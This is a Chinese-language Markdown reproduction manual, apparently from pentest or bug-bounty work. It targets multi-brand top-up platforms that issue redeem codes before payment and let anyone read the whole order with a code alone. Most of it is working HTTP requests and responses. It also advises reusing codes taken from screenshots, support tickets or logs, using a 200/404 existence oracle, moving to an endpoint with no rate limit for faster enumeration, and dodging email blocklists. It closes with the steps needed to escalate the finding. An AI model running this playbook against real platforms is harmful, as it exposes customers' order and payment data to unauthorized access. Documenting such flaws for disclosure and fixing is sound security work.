@@ -1,0 +1,194 @@
+# 代充平台「未付款即发兑换码 + 单凭码反查整单」复现手册
+
+## 0. 适用面
+
+多品牌代充/虚拟商品平台：前端品牌站（`<SITE_A>`、`<SITE_B>`、`<SITE_C>` …）与统一后端 API（`api.<平台域>`）分离；前端 bundle 注入 `X-Site-Host` / `X-Site-Assertion`；项目里能 grep 到 `/api/content/site`、`/api/orders`、`/api/redeem/verify` 三个路由即可套用。同一后端常挂多个品牌站，订单库共享。
+
+先确认一个关键前提，否则会误判成「没有这个面」：**订单侧与兑换侧是同一个后端、同一套码命名空间**。品牌站建单响应里回吐的 `redeemCode` 可以直接打统一 API 的 `/api/redeem/verify` 解出整单——不要预设「订单码」和「兑换码」是两套互不相通的东西（该误判已在实例上被推翻，见 §6）。
+
+## 1. 前置条件
+
+- 零账号 / 零 Cookie / 零 Authorization / 零验证码。
+- 只需一枚服务端真实签发的码：自控单 create 响应回吐的 `redeemCode` 即可；历史快照、截图、客服工单、日志里的码同样可用。
+- 无需 `lookupToken`、无需 `X-Site-Assertion`、无需订单级 token。
+- `GET /api/content/site?host=<SITE>` 匿名下发 `siteAssertion`（约 600s TTL，仅绑 host 声明，不绑会话/客户端）——只有建单步骤需要它，读单步骤不需要。
+- 必须直连：`curl --noproxy '*'`（走记录代理会改写响应体，是本类目标最常见的假阴性）。
+- 建单 email 必须真实域（example.com 等被黑名单拒绝），password 6 位数字。
+- 下单间隔 ≥4–6s，否则 429。
+
+## 2. 取站点凭证（仅建单需要）
+
+```http
+GET /api/content/site?host=<SITE> HTTP/1.1
+Host: api.<平台域>
+Origin: https://<SITE>
+```
+
+```json
+HTTP 200
+{"data":{"siteAssertion":"eyJ2IjoxLCJob3N0Ijoi...","...":"..."}}
+```
+
+payload 解码后仅含 `{"v":1,"host":"<SITE>","exp":...}`，不绑会话、不绑客户端、不绑 IP。该匿名签发本身是相邻问题，本手册只用它完成建单前置。
+
+## 3. 建单：未付款即回吐 redeemCode / lookupToken
+
+```http
+POST /api/orders HTTP/1.1
+Host: api.<平台域>
+Origin: https://<SITE>
+Content-Type: application/json
+X-Site-Host: <SITE>
+X-Site-Assertion: <第 2 步取得>
+
+{"email":"qa<rand>@gmail.com","password":"<6位数字>","sku":"SKU-WARRANTY","quantity":1,
+ "device":"pc","source":"<SITE>-web/LIST-000028","locale":"zh-CN","idempotencyKey":"<唯一串>"}
+```
+
+```json
+HTTP 201
+{"success":true,"data":{"order":{
+  "orderNo":"YLJ2611120301826863",
+  "status":"pending_payment",
+  "payableAmount":"¥109",
+  "redeemCode":"LIGHT-XXXX-XXXX",
+  "lookupToken":"<REDACTED>",
+  "fulfillment":{"route":"manual_fallback","status":"awaiting_payment","deliveryAvailable":false}
+}}}
+```
+
+要点：
+- `sku` 常为占位符（前端 chunk 推导），真正商品与价格由 `source` 里的 `LIST-xxxxxx` 决定。
+- 状态是 `pending_payment`，但兑换码已生成并随响应下发，等于支付前先发票。
+- `lookupToken` 与 `redeemCode` 一并明文返回给建单方。
+
+## 4. 单凭 redeemCode 读整单（核心判据）
+
+```http
+POST /api/redeem/verify HTTP/1.1
+Host: api.<平台域>
+Content-Type: application/json
+
+{"code":"LIGHT-XXXX-XXXX"}
+```
+
+```json
+HTTP 200
+{"success":true,"data":{"order":{
+  "orderNo":"YLJ2611120301826863",
+  "locale":"zh-CN",
+  "email":"dks****zvp@gmail.com",
+  "sku":"SKU-WARRANTY",
+  "status":"pending_confirm",
+  "productName":"…",
+  "quantity":1,
+  "unitPrice":"¥109",
+  "amount":"¥109",
+  "payableAmount":"¥109",
+  "createdAt":"2026-11-12 10:48:54",
+  "statusTime":"2026-11-12 10:53:06",
+  "redeemCode":"",
+  "fulfillment":{"route":"manual_fallback","status":"awaiting_payment","deliveryKind":"code","deliveryAvailable":false},
+  "warrantyUntil":"2026-12-12",
+  "paymentChannel":"alipay_personal",
+  "paymentCodeImage":"https://api.<平台域>/api/content/pay-qr?channel=alipay_personal&v=<hash>",
+  "paymentOptions":[{"channel":"alipay_personal","channelLabel":"支付宝","codeImage":"…"}],
+  "paymentAmount":"¥108.10",
+  "fiatPaymentMethods":[{"method":"alipay_qr","feeRateBps":0,"serviceFeeAmount":"¥0.00","finalAmount":"¥108.10"},{"method":"wechat_qr","feeRateBps":0},{"method":"alipay_quick","feeRateBps":150,"feeBearer":"user","serviceFeeAmount":"¥1.64","finalAmount":"¥110.64"},{"method":"wechat_quick","feeRateBps":150,"serviceFeeAmount":"¥1.64","finalAmount":"¥110.64"}],
+  "paymentExpireAt":"2026-11-12 11:18:54",
+  "paidClaimedAt":"2026-11-12 10:53:06",
+  "paymentProvider":"personal_code"
+}}}
+```
+
+判据：
+- 200 且 `data.order.orderNo` 与建单响应一致；
+- 全程无 Cookie、无 Authorization、无 `X-Site-Assertion`、无 `X-Site-Host`、无 `X-Order-Lookup-Token`、无 `lookupToken`；
+- 响应含脱敏邮箱、面额与实付金额、状态机、支付渠道、收款码 URL、支付有效期、`paidClaimedAt`；
+- 读取侧 `redeemCode` 字段恒为空 ⇒ 该端点只做「码→订单」映射，不回吐交付物（定级依据）；
+- 无效码 `{"code":"LIGHT-AAAA-BBBB"}` → `404 {"success":false,"error":{"code":"REDEEM_CODE_NOT_FOUND","message":"未匹配到兑换码。"}}`（95B），排除「无条件放行」，200/404 构成稳定的码存在性 oracle。
+
+限流：`/api/redeem/verify` 约 10 次/40 秒（第 11 发 429，`Retry-After` 首值 40）。做存在性批量判定必须降速；同族 `/api/prepaid/query` 在实测中零限流，是更快的枚举面（见知识库阴性/限流分裂条目）。
+
+## 5. 跨品牌 / 跨租户头不校验
+
+- 同一 `redeemCode`，把 `X-Site-Host` 与 `Origin` 换成 `<SITE_B>` → 仍 `200` 返回同一 `orderNo`。
+- 去掉 `X-Site-Assertion` → 仍 `200` 同一单。
+- 历史快照复核：请求头只有 `Content-Type` + `X-Site-Host: <SITE_B>`（**完全没有** `X-Site-Assertion`）→ `200` 解出该品牌站下的订单（`status=voided`），证明站点断言不是该端点的门禁，且码可跨品牌站解。
+- 结论：`/api/redeem/verify` 既不校验站点断言，也不做租户绑定；一个品牌站的码可在另一品牌站头下读出。
+
+## 6. 订单码与 redeem 码同命名空间（推翻「不互通」误判）
+
+历史结论曾认为「订单侧码与 redeem 命名空间不互通」，实测推翻：品牌站订单创建响应里回吐的 `redeemCode`（形如 `LIGHT-XXXX-XXXX`）原样打到统一 API 的 `/api/redeem/verify`，即返回该码所属订单的完整对象，不需要 `lookupToken`、不需要登录、不需要站点断言。
+
+```http
+POST /api/redeem/verify HTTP/1.1
+Host: api.<平台域>
+Content-Type: application/json
+
+{"code":"<自控单 create 响应里的 redeemCode>"}
+```
+
+```json
+HTTP 200 | content-length: 2012
+{"success":true,"data":{"order":{
+  "orderNo":"<自控单号>","email":"i98*00a@<mail域>","sku":"SKU-WARRANTY",
+  "status":"pending_confirm","amount":"¥109","payableAmount":"¥109",
+  "paymentChannel":"alipay_personal",
+  "paymentCodeImage":"https://api.<平台域>/api/content/pay-qr?channel=alipay_personal&v=<hash>",
+  "paymentAmount":"¥108.10","paymentExpireAt":"…","paidClaimedAt":"…",
+  "fulfillment":{"route":"manual_fallback","status":"awaiting_payment","deliveryKind":"code","deliveryAvailable":false},
+  "source":"<SITE_A>-web/LIST-000028"
+}}}
+```
+
+复用要点：
+- 手上有任一品牌站的建单响应，就等于拿到了该单的读取凭据，不必再去猜订单号 / 抢 token；
+- 复核时优先用「建单 → 立刻用其 redeemCode 反查」闭环，回显的 `orderNo` 必须与建单一致；
+- 阴性对照必须做（自造码 404），否则无法区分「端点放行一切」与「按码命中」。
+
+## 7. 大额单回吐内部支付/风控配置
+
+把 `listingId` 换成高价位档（如 `LIST-000046`，¥2899）后，201 响应额外包含：
+
+```json
+"highAmountPayment":{"thresholdCents":100000,"hidePersonalCode":true,"waiveCustomerFee":true},
+"fiatPaymentMethods":[{"method":"alipay_quick","feeRateBps":0,"feeBearer":"platform"}],
+"operationLogs":["冻结大额支付规则：商品金额 ¥2899，超过门槛 ¥1000；隐藏个人码：是；人民币在线支付免客户服务费：是。"]
+```
+
+泄露的是资金下发链路的执行参数：大额门槛、个人收款码隐藏开关、各法币通道费率与手续费承担方、履约路由（manual / manual_fallback）与交付类型。响应里**没有**成本价/供货商字段。
+
+## 8. 码形态与枚举边界
+
+- 形态：`LIGHT-XXXX-XXXX`（大写字母数字）。
+- 自控 3 笔测试单样本互不相同，与 `orderNo`/邮箱无可观察映射。
+- A 码只返回 A 单、B 码只返回 B 单，不存在跨单复用。
+- 因此码是**单凭据**：泄露即等于订单读取权，但不可从公开数据推导。
+- 建单响应回吐的 `redeemCode` 与 redeem 侧是同一命名空间（见 §6），故「拿到建单响应 = 拿到订单读取权」。
+- 泄露面：建单响应、浏览器历史、截图、客服工单、日志、前端落库缓存。
+
+## 9. 其他兑换入口（阴性）
+
+- `POST /api/prepaid/validate|query|redeem|credentials/validate {"code":"<码>"}` → 全 404 `CONTENT_NOT_FOUND`（订单级真码亦统一 NOT_FOUND，别在这里耗时间）。
+- `POST /api/recharge/verify {"cardCode":"<码>"}`、`POST /api/recharge/submit` → 503 `INTERNAL_ERROR`（充值通道维护中，与 `/api/content/site` 的 `capabilities.selfServiceRechargeEnabled=false` 一致）。
+- 结论：当前只有 `/api/redeem/verify` 可读单。
+
+## 10. 履约边界与定级
+
+- 未付款状态下 `fulfillment.status=awaiting_payment`、`deliveryAvailable=false`，读取侧 `redeemCode` 恒为空，未取到真实交付物。
+- 定级 **medium**：泄露面为码→订单详情（脱敏邮箱、订单号、面额/实付、状态、支付通道、收款码 URL、支付有效期、内部支付/风控执行参数）；「命名空间互通」只是扩大了可达的码面，不改变交付边界。
+- 若要升 critical，需补：用 redeemCode 在兑换接口换到实际交付物（成品账号/兑换凭证），或驱动履约状态越过 `awaiting_payment`。
+
+## 11. 失败原因
+
+| 现象 | 原因 |
+|---|---|
+| 400 / 邮箱被拒 | 用了 example.com 等黑名单域，换真实域邮箱 |
+| 429 | 建单间隔 <4–6s |
+| 401/403 | assertion 过期（约 10 分钟）或 Host/Origin 与 assertion 的 host 不一致 |
+| 全部请求 000 / 响应异常 | 走了记录代理，改用 `--noproxy '*'` |
+| 201 但无 redeemCode | 该 listing 档位不走预生成，换低价档 SKU-WARRANTY 再试 |
+| `404 REDEEM_CODE_NOT_FOUND` | 码抄错（大小写敏感）、码不属该后端（不同平台）或订单已清理 |
+| 读单返回 200 但字段缺失 | 目标版本较旧/较新，按实际回显裁剪判据字段，不要死盯 `fufile`/`fulfillment` 命名 |
+| 价格篡改无效 | 服务端按 listing 权威定价，客户端金额字段被忽略（阴性方向） |
